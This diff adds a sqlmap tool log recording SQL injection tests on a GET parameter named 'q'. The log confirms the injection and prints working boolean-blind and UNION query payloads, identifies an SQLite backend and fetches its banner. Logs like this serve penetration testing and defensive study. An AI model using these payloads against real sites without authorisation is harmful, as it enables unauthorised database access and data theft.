@@ -1,0 +1,39 @@
+        ___
+       __H__
+ ___ ___[.]_____ ___ ___  {1.10.11#stable}
+|_ -| . [.]     | .'| . |
+|___|_  ["]_|_|_|__,|  _|
+      |_|V...       |_|   https://sqlmap.org
+
+[*] starting @ 04:30:01 /2026-11-23/
+
+[04:30:01] [INFO] parsing HTTP request from '/tmp/sqlmap-xyz/request.txt'
+[04:30:02] [INFO] testing connection to the target URL
+[04:30:02] [INFO] testing if the target URL content is stable
+[04:30:03] [INFO] testing if GET parameter 'q' is dynamic
+[04:30:03] [INFO] GET parameter 'q' appears to be dynamic
+[04:30:04] [INFO] heuristic (basic) test shows that GET parameter 'q' might be injectable (possible DBMS: 'SQLite')
+[04:30:05] [INFO] testing for SQL injection on GET parameter 'q'
+[04:30:10] [INFO] GET parameter 'q' is 'Generic UNION query (NULL) - 1 to 20 columns' injectable
+[04:30:11] [INFO] checking if the injection point on GET parameter 'q' is a false positive
+GET parameter 'q' is vulnerable. Do you want to keep testing the others (if any)? [y/N] N
+sqlmap identified the following injection point(s) with a total of 143 HTTP(s) requests:
+---
+Parameter: q (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: q=1 AND 1734=1734
+
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 8 columns
+    Payload: q=1 UNION ALL SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,CHAR(113)
+---
+[04:30:11] [INFO] testing SQLite
+[04:30:11] [INFO] confirming SQLite
+[04:30:11] [INFO] the back-end DBMS is SQLite
+back-end DBMS: SQLite
+[04:30:12] [INFO] fetching banner
+banner: '3.x'
+[04:30:12] [INFO] fetching current user
+[04:30:12] [WARNING] on SQLite it is not possible to enumerate the current user
+[*] ending @ 04:30:12 /2026-11-23/
